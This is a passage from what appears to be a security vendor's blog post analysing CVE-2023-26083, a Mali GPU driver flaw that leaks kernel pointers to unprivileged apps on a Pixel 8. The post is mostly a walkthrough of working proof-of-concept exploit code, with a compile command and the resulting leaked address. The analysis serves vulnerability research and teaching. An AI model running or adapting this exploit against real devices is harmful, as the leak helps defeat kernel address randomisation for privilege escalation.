+Each message’s content varies based on its Message ID. The serialized message buffer we talk of depends on the passed Message ID. For instance, messages with the ID `KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT` will make a call to <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/mali_kbase_tracepoints.c;l=2502>. Another interesting one for exploration is `KBASE_TL_KBASE_NEW_KCPUQUEUE`, which is triggered whenever a new KCPU queue is allocated.
+
+The driver’s code logs specific GPU events. For instance, creating a new kCPU queue triggers `kbasep_kcpu_queue_new()`. That function, after allocating the `kbase_kcpu_command_queue` object, calls a logging helper that writes the event `KBASE_TL_KBASE_NEW_KCPUQUEUE` into the ring buffer. This event typically contains the pointer to the newly allocated queue (`kbase_kcpu_command_queue`). Internally, the logging helper uses a function like `__kbase_tlstream_tl_kbase_kcpuqueue_new()`.
+
+`KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT` and `__kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait` is where the vulnerability exists. Let’s take a look at this function is further detail to see why its vulnerable.
+
+### The function __kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait() Explained
+
+The following is the snippet of code for the function `__kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait` from the link <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/mali_kbase_tracepoints.c;l=2502>.
+
+``` plaintext
+void __kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait(
+    struct kbase_tlstream *stream,
+    const void *kcpu_queue,
+    const void *fence
+)
+{
+    const u32 msg_id = KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT;
+    const size_t msg_size = sizeof(msg_id) + sizeof(u64)
+        + sizeof(kcpu_queue)
+        + sizeof(fence)
+        ;
+    char *buffer;
+    unsigned long acq_flags;
+    size_t pos = 0;
+    buffer = kbase_tlstream_msgbuf_acquire(stream, msg_size, &acq_flags);
+    pos = kbasep_serialize_bytes(buffer, pos, &msg_id, sizeof(msg_id));
+    pos = kbasep_serialize_timestamp(buffer, pos);
+    pos = kbasep_serialize_bytes(buffer,
+        pos, &kcpu_queue, sizeof(kcpu_queue));
+    pos = kbasep_serialize_bytes(buffer,
+        pos, &fence, sizeof(fence));
+    kbase_tlstream_msgbuf_release(stream, acq_flags);
+}
+```
+
+The vulnerability lies in the fact that certain kernel pointers are serialized directly into the ring buffer as part of the timeline messages without being sanitized or stripped. Specifically, in `__kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait`, some events store the addresses of kernel objects such as:
+
+- `kbase_kcpu_command_queue` pointer
+
+- `dma_fence` pointer
+
+`kcpu_queue` is a pointer to `struct kbase_kcpu_command_queue` and `fence` is a pointer to a `dma_fence` object. Both of these are kernel addresses. They are **serialized** with `kbasep_serialize_bytes(buffer, pos, &ptr, sizeof(ptr))` directly into the timeline stream.
+
+Note the calls to:
+
+``` plaintext
+pos = kbasep_serialize_bytes(buffer, pos, &kcpu_queue, sizeof(kcpu_queue));
+pos = kbasep_serialize_bytes(buffer, pos, &fence, sizeof(fence));
+```
+
+This code writes the pointer in its full 64-bit form into the buffer. In our case, the code copies the raw pointer values (`kcpu_queue` and `fence`) into the timeline stream buffer. Then, the user process reading from the ring buffer obtains these addresses. So, a user-space process reading the timeline ring buffer sees the raw addresses in events matching known message IDs (e.g., `KBASE_TL_KBASE_NEW_KCPUQUEUE` or `KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT`).
+
+Talking about it further, the `__kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait` function shown to us serializes kernel pointers, such as `kbase_kcpu_command_queue` and `dma_fence`, directly into the ring message buffer.
+
+Here is the code for `kbasep_serialize_bytes` that can be found at <https://cs.android.com/android/kernel/superproject/+/android-gs-shusky-5.15-android14-qpr3:private/google-modules/gpu/mali_kbase/tl/mali_kbase_tl_serialize.h;l=44>.
+
+``` plaintext
+static inline size_t kbasep_serialize_bytes(char *buffer, size_t pos, const void *bytes, size_t len)
+{
+    KBASE_DEBUG_ASSERT(buffer);
+    KBASE_DEBUG_ASSERT(bytes);
+    memcpy(&buffer[pos], bytes, len);
+    return pos + len;
+}
+```
+
+Hence the pointer is copied in full with no sanitization.
+
+Our target function is called when a fence is enqueued on a kCPU command queue. Once the driver finishes constructing the message, it calls `kbase_tlstream_msgbuf_release()` to finalize the message in the ring buffer. This makes it visible to the user space side of the ring buffer. User space then reads from this ring buffer using an acquired file descriptor, and in the process receives the pointer verbatim.
+
+The ring buffer is a shared memory region or a special read interface accessible through the file descriptor returned in step 2. So, all the user-space process must do is `read()` from that file descriptor, parse out the message ID in each block of data, and extract any pointer-sized fields. Because of the straightforward format (message ID, timestamp, pointer), the user application can easily detect which message ID corresponds to “new kCPU queue” or “enqueue fence wait” and thus retrieve those pointer fields.
+
+This is the underlying reason why the vulnerability is “exploitable”. Because the user-space process can read the timeline stream via normal read operation, and these pointers are stored directly in the ring buffer - on the acquired file descriptor, these kernel pointers become visible to unprivileged user processes, thereby **leaking** sensitive kernel addresses. Leaked addresses are typically used alongside another bug (like a use-after-free or arbitrary write). Knowing memory locations transforms guesswork into deterministic exploitation.
+
+### Exploiting the bug
+
+So here is recap of how we’ll try and exploit the issue.
+
+The exploit leverages the `kbase_api_tlstream_acquire` ioctl command to read the ring buffer containing serialized messages. By monitoring messages with the ID `KBASE_TL_KBASE_NEW_KCPUQUEUE`, we will try to retrieve the address of the `kbase_kcpu_command_queue` object.
+
+Here are the steps involved in the process:
+
+- **Open the Mali Device**: We’ll opens the Mali device (`**/dev/mali0**`) and performs necessary initialization and handshake with the kernel driver using `KBASE_IOCTL_VERSION_CHECK` and `KBASE_IOCTL_SET_FLAGS`. This establishes communication with the GPU driver.
+
+- **Acquire Timeline Stream**: We will use `KBASE_IOCTL_TLSTREAM_ACQUIRE` ioctl to obtain a file descriptor for the timeline stream. Basically, the exploit acquires a file descriptor for the timeline stream using `kbase_api_tlstream_acquire` with the `BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS` flag. This flag enables the necessary tracepoints for the exploit to work.
+
+- **Create KCPU Queue**: Invoke `kbasep_kcpu_queue_new` to create a new KCPU queue, using `KBASE_IOCTL_KCPU_QUEUE_CREATE` which triggers the `KBASE_TL_KBASE_NEW_KCPUQUEUE` message. So, A new kCPU queue is created using `kbasep_kcpu_queue_new`. This triggers the allocation of a `kbase_kcpu_command_queue` object in the kernel and the generation of the `KBASE_TL_KBASE_NEW_KCPUQUEUE` message in the timeline stream.
+
+- **Monitor Timeline Stream and Read Ring Buffer**: Continuously read from the ring buffer using `read()` and parse messages to locate the one with `msg_id` equal to `KBASE_TL_KBASE_NEW_KCPUQUEUE`. When this message is found, the exploit extracts the kernel address of the `kbase_kcpu_command_queue` object from the message buffer. This will contain the leaked kernel pointer.
+
+- **Extract Kernel Pointer**: Once the relevant message is identified, extract the serialized `kcpu_queue` pointer from the buffer and print it.
+
+This process effectively leaks a kernel pointer to user space, which can be instrumental in crafting further exploits. We can use it to find out the kernel base by subtracting known offsets. For instance, if the attacker has the address of a function pointer or struct known to be at a fixed offset from the main kernel base, they can do: `{kernel_base} = {leaked_pointer} - {offset_to_the_object}`
+
+Note: In our next blog we’ll chain this address leak vulnerability with another one that provides arbitrary read/write to escalate privileges to root on our Pixel 8 device. For instance, think about what might happen if we overwrite function pointers in the `kcpu_queue` object or in some other relevant kernel structure that we can reliably locate.
+
+### Exploit CVE-2023-26083 using PoC
+
+A really good exploit code for this can be found at <https://github.com/0x36/Pixel_GPU_Exploit>. We’ll use a modified stripped version of this which focuses on only CVE-2023-26083 (available on request via our [Contact Us](https://www.8ksec.io/contact-us/) page).
+
+Let’s break down our PoC exploit code based on the same steps we talked about in the Exploiting the bug section.
+
+- Open the Mali Device
+
+- Acquire Timeline Stream
+
+- Create KCPU Queue
+
+- Monitor Timeline Stream and Read Ring Buffer
+
+- Extract Kernel Pointer
+
+### I) Open the Mali Device
+
+In the poc code you’ll find `device_config` .
+
+``` plaintext
+struct device_config {
+        const char *fingerprint;
+};
+struct device_config dev_conf[] = {
+        [0] = {                /*mydevice*/
+                "google/shiba/shiba:14/UD1A.231105.004/11010374:user/release-keys",
+        }
+};
+```
+
+In our case, we are targeting a Pixel 8 device running Android 14 without the patch for CVE-2023-26083. You can use the code shown above to set up multiple devices and select between them based on their device fingerprints. It can also be used for attacks where each entry has device-specific kernel offsets for privilege escalation. For the pointer leak, these offsets are not strictly necessary, so we’ll just use the device fingerprint. In our next blog we’ll use a modified version of this with additional device specific offsets for our Pixel 8 device.
+
+The exploit first verifies that the target device’s fingerprint matches the one specified in the code. If the fingerprints don’t match, the exploit is aborted to prevent the device from entering an unpredictable state.
+
+If the fingerprints don’t match, the exploit is aborted to prevent the device from entering an unpredictable state. You can see this check in the `mali_exploit()` function as shown in the snippet below:
+
+``` plaintext
+int mali_exploit(void)
+{
+        int err = 0;
+        conf = get_device_config();
+        if(!conf)
+                return -1;
+        /* getchar(); */
+        fd_limit_up();
+        int fd = open_device("/dev/mali0");
+        ...
+}
+```
+
+The function `fd_limit_up()` is as shown in the code below:
+
+``` plaintext
+void fd_limit_up()
+{
+        struct rlimit lim = {};
+        if(getrlimit(RLIMIT_NOFILE, &lim)) {
+                perror("getrlimit");
+                exit(-1);
+        }
+        lim.rlim_cur = lim.rlim_max;
+        if(setrlimit(RLIMIT_NOFILE, &lim)){
+                perror("setrlimit");
+                exit(-1);
+        }
+}
+```
+
+The function `fd_limit_up()` raises the file descriptor limit (`RLIMIT_NOFILE`) to its maximum allowed value. This is done here to ensure that operations (such as reading from a stream) are not hindered by low resource limits. Increasing the file descriptor limit and reading buffer data to extract a 64-bit kcpu_queue value, ensures that message IDs and IDs match specific criteria.
+
+We can see that the PoC code opens the Mali device at `/dev/mali0` and then communicates with the driver using several ioctl calls. These ioctls are specific to the Mali driver and can be seen in the snippet below:
+
+``` plaintext
+int fd = open_device("/dev/mali0");
+struct kbase_ioctl_version_check cmd = {.major = 1, .minor = -1};
+kbase_api_handshake(fd, &cmd);
+```
+
+This is the version check handshake we talked about before. The `KBASE_IOCTL_VERSION_CHECK` ioctl is sent to verify that the driver version is what the exploit expects. This handshake helps ensure compatibility with the target’s driver interface.
+
+We then use the KBASE_IOCTL_SET_FLAGS to configure the driver to set context flags.
+
+We can see that the PoC code opens the Mali device at `/dev/mali0` and then communicates with the driver using several ioctl calls. These ioctls are specific to the Mali driver and can be seen in the snippet below:
+
+``` plaintext
+struct kbase_ioctl_set_flags flags = {0};
+kbase_api_set_flags(fd,&flags);
+```
+
+Setting flags can alter the behavior of the driver in ways that may be exploitable. In our case we just pass it as 0 for now to initialize it well.
+
+If everything goes well, you should now have an established communication with the Mali GPU driver.
+
+### II) Acquire Timeline Stream
+
+Allocating and initializing `kcpu_args` is one of the first steps in the exploit. In the PoC code, you’ll see the `struct kcpu_args` is defined as follows:
+
+``` plaintext
+struct kcpu_args {
+        int fd;
+        int streamfd;
+        __u32 kcpu_id;
+        __u32 kctx_id;
+        __u64 kcpu_kaddr;
+};
+```
+
+You can see it being used in the code next as follows:
+
+``` plaintext
+struct kcpu_args *ta = (struct kcpu_args *)calloc(sizeof(*ta),1);
+ta->fd = fd;
+```
+
+This code sets up a container for all the relevant information (file descriptors and IDs) that will be used throughout the exploitation process. By ensuring the memory is zeroed out initially, the code avoids unintended behavior that might arise from uninitialized data.
+
+Setting `ta->fd` immediately links the structure to the open Mali device, allowing subsequent functions to use this handle to communicate with the kernel driver via ioctl calls.
+
+Next, from user space can request a file descriptor for reading from this ring buffer using the `KBASE_IOCTL_TLSTREAM_ACQUIRE` call. We acquire a timeline stream using the following code:
+
+``` plaintext
+ta->streamfd = kbase_api_tlstream_acquire(ta->fd, BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS);
+if(ta->streamfd < 0) {
+    perror("kbase_api_tlstream_acquire");
+    exit(0);
+}
+```
+
+The code for the `kbase_api_tlstream_acquire()` function is as shown below:
+
+``` plaintext
+int kbase_api_tlstream_acquire(int fd, __u32 flags)
+{
+        struct kbase_ioctl_tlstream_acquire data = { .flags = flags};
+        int ret = ioctl(fd,KBASE_IOCTL_TLSTREAM_ACQUIRE ,&data);
+        if(ret < 0) {
+                perror("ioctl(KBASE_IOCTL_TLSTREAM_ACQUIRE)");
+                exit(0);
+        }
+        return ret;
+```
+
+So effectively, ioctl `KBASE_IOCTL_TLSTREAM_ACQUIRE` is used to obtain a timeline stream file descriptor ring buffer. The `BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS` flag tells the driver to enable CSF (Command Stream Frontend) tracepoints. These tracepoints are later used to leak kernel addresses.
+
+Next, based on the code snippets below, the context ID is retrieved via the `KBASE_IOCTL_GET_CONTEXT_ID` ioctl. This ID is later used to filter the messages coming from the stream, ensuring that the leaked information corresponds to the current operation. So, the exploit sets `BASE_TLSTREAM_ENABLE_CSF_TRACEPOINTS` to enable certain GPU tracepoints, ensuring the ring buffer logs messages about CPU queues.
+
+``` plaintext
+ta->kctx_id = kbase_api_get_context_id(ta->fd);
+```
+
+The definition for `kbase_api_get_context_id()` function is as shown below:
+
+``` plaintext
+__u32 kbase_api_get_context_id(int fd)
+{
+        struct kbase_ioctl_get_context_id info = {};
+        int ret = ioctl(fd,KBASE_IOCTL_GET_CONTEXT_ID,&info);
+        do_dbg("kbase_api_get_context_id() id = %dn",info.id);
+        if(ret) {
+                perror("ioctl(KBASE_IOCTL_GET_CONTEXT_ID)");
+                exit(0);
+        }
+        return info.id;
+}
+```
+
+### III) Create KCPU Queue
+
+Next, we can see a code as shown below:
+
+``` plaintext
+ta->kcpu_id = kbasep_kcpu_queue_new(ta->fd);
+```
+
+When an event like `kcpu_queue_new` is triggered:
+
+- The driver calls a function akin to `__kbase_tlstream_msgbuf_acquire(stream, size, &acq_flags)` to allocate space within the ring buffer.
+
+- It writes: `msg_id` (4 bytes)
+
+- A 64-bit timestamp
+
+- One or more pointers (`kcpu_queue`, `dma_fence`, etc.)
+
+- The driver then releases the buffer slice (`kbase_tlstream_msgbuf_release()`), making it visible to the user space side of the ring buffer.
+
+The code for the function `kbasep_kcpu_queue_new()` is shown below.
+
+``` plaintext
+int kbasep_kcpu_queue_new(int fd)
+{
+        struct kbase_ioctl_kcpu_queue_new  info = {};
+        int ret = ioctl(fd,KBASE_IOCTL_KCPU_QUEUE_CREATE,&info);
+        if(ret) {
+                perror("ioctl(KBASE_IOCTL_KCPU_QUEUE_CREATE)");
+                exit(0);
+        } else {
+                return info.id;
+        }
+        return ret;
+}
+```
+
+Effectively, looking at these snippets we as attackers creates a new kCPU queue by sending the `KBASE_IOCTL_KCPU_QUEUE_CREATE` ioctl. Every time a new kcpu queue is allocated, the driver emits a timeline message containing details about the allocation. The driver allocates a new `kcpu_queue` and logs this event internally using a message with ID `KBASE_TL_KBASE_NEW_KCPUQUEUE` (identified as message ID 59 in the exploit) to the timeline ring buffer.
+
+### IV) Monitor Timeline Stream and Read Ring Buffer
+
+Then, the PoC shows the following line:
+
+``` plaintext
+ta->kcpu_kaddr = get_kcpu_kaddr(ta);
+```
+
+This makes a call to the function `get_kcpu_kaddr()` which is declared in the code as follows:
+
+``` plaintext
+__u64 get_kcpu_kaddr(struct kcpu_args *args)
+{
+
+#define KBASE_TL_KBASE_NEW_KCPUQUEUE 59
+        struct kcpu_args *ta = args;
+        char buf[0x1000] = {};
+        ssize_t rb = 0;
+        do {
+                rb = read(ta->streamfd,buf,sizeof(buf));
+                char *p = buf;
+                for(ssize_t i=0; i < rb - 0x24; i++, p++) {
+                        __u32 msg_id =  *(__u32 *)(p );
+                        __u32 id =  *(__u32 *)(p + (32 - 12));  /* kcpu_queue_id */
+                        __u32 kid =  *(__u32 *)(p + (36 - 12)); /* kernel_ctx_id */
+                        if((msg_id == KBASE_TL_KBASE_NEW_KCPUQUEUE) && (id == ta->kcpu_id) 
+                           && (kid == (ta->kctx_id ))) {
+                                __u64 kcpu_queue = *(__u64 *)(p + (24 - 12));
+                                return kcpu_queue;
+                        }
+                }
+        } while((rb >= 0) &&  ta->kcpu_kaddr  == 0);
+        return 0;
+}
+```
+
+This function reads from the timeline stream, parsing messages to locate those with the `KBASE_TL_KBASE_NEW_KCPUQUEUE` ID. So it loop scans for the `msg_id == 59`. Upon identifying such a message, it interprets the subsequent bytes as the pointer. It extracts the `kbase_kcpu_command_queue` kernel pointer (`kcpu_queue`) and returns it, effectively leaking a kernel pointer to user space.
+
+### (V) Extract Kernel Pointer
+
+Once the relevant message is identified, we extract the serialized `kcpu_queue` pointer from the buffer and print it using the following code.
+
+``` plaintext
+do_print("[+] Got the kcpu_id (%d) kernel address = 0x%llx  from context (0x%x)n",
+                 ta->kcpu_id,ta->kcpu_kaddr,ta->kcpu_id);
+```
+
+### CVE-2023-26083 exploit in action
+
+To compile the exploit you can download the latest version of Android NDK using the Android developer website at <https://developer.android.com/ndk/downloads>. We are on an arm64 based Mac and the command we’ll be using it going to be the following:
+
+``` plaintext
+NDK/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android34-clang++ -static-libstdc++ -w -Wno-c++11-narrowing -g -O0 poc_working_leak.cpp -o poc -llog
+```
+
+You’ll see a few compiler flags are being used in the code. Here is the details about it:
+
+- `-static-libstdc++`: Statically links the C++ standard library (`libstdc++`) into the executable. This ensures the executable doesn’t rely on dynamic versions of the library on the target system.
+
+- `-w`: Suppresses **all warnings** during compilation.
+
+- `-Wno-c++11-narrowing`: Specifically disables warnings about narrowing conversions in C++11 (e.g. converting from a larger to a smaller data type without an explicit cast).
+
+- `-g`: Includes **debugging information** in the compiled binary, useful for debugging with tools like `gdb`.
+
+- `-O0`: Disables all optimizations, making debugging easier as the code closely resembles the source.
+
+Now is the moment of truth. Let’s compile and run this exploit on our Pixel 8 device and see if it works.
+
+![CVE-2023-26083 exploit output on Pixel 8 device showing a leaked kernel address starting with 0xfffff](https://www.8ksec.io/images/blog/cve26083-2.png)
+
+As you can see in the screenshot above we leaked an address starting with 0xfffff indicating that the leaked address is a kernel address.
+
+### Conclusion
+
+In summary, the Mali GPU driver’s timeline stream mechanism allowed unprivileged attackers to obtain direct kernel pointers via normal read operations on a ring buffer. The posted exploit demonstrates how an unprivileged application can easily leak the address of `kbase_kcpu_command_queue`. CVE-2023-26083 allows a non-privileged user to make valid GPU processing operations that expose sensitive kernel metadata. The issue was also found by Project Zero team to be used in the wild. The issue was later fixed by preventing unprivileged access to the tlstream facility. Note that even though Google reported that the issue was patched in March 2023, however the issue was exploitable on October 2023 version of our Pixel 8 device. It was eventually fixed in the December 2023 Security Update Bulletin
+
+In our next blog we’ll chain this address leak vulnerability with another one that provides arbitrary read/write to escalate privileges to root on our Pixel 8 device.
+
+For more information on the Mali GPU driver and the specific details of this vulnerability refer to the following links:
+
+- <https://github.com/0x36/Pixel_GPU_Exploit>
+
+- <https://nvd.nist.gov/vuln/detail/cve-2023-26083>
+
+- <https://googleprojectzero.blogspot.com/2023/09/>
+
+## Explore Our On-Demand Courses
+
+If you’re interested in diving deeper into topics like kernel panic analysis, vulnerability research, and low-level system debugging, [8ksec Academy](https://academy.8ksec.io) offers a wide range of on-demand courses tailored for security professionals and enthusiasts.
+
+Visit [academy.8ksec.io](https://academy.8ksec.io) to explore our full catalog of courses. Whether you’re a beginner or an experienced professional, you’ll find resources to enhance your skills and stay ahead in the fast-evolving field of Mobile Security.
+
+Feel free to reach out to us at support@ to ask any questions related to our blogs or any future blogs that you would like to see.
+
+Have a great day !
+
+## Recommended Training
+
+![Offensive Android Internals](https://www.8ksec.io/images/training/logo_androidinternalstraining.jpeg)
+
+Live Training
+
+### [Offensive Android Internals](https://www.8ksec.io/offensive-android-internals/)
+
+Dig into Android internals and reverse engineer APKs, native libraries and system binaries.
+
+3 days Online / On-site Mobile Security
+
+View course details
+
+Also On-Demand
+
+![Offensive Android Internals](https://www.8ksec.io/images/courses/offensive-android.jpg)
+
+### [Offensive Android Internals](https://academy.8ksec.io/course/offensive-android-internals)
+
+Same syllabus, self-paced. Lifetime access to videos, labs and updates on 8kSec Academy.
+
+Enroll on Academy
+
+## Get in Touch
+
+Want to learn these techniques hands-on, or need help assessing your own mobile or AI stack? We run live and on-demand trainings, offer mobile-security certifications, and take on penetration-testing engagements. Pick the door that fits.
+
+[](https://www.8ksec.io/training/)
+
+Trainings
+
+Live courses & public schedule
+
+[](https://www.8ksec.io/certifications/)
+
+Certifications
+
+Validate your mobile-security skills
+
+[](https://www.8ksec.io/contact-us/)
+
+Contact Sales
+
+Pentesting & security services
+
+We respond within one business day. Visit our [events page](https://www.8ksec.io/public-training/) to see where we'll be next.
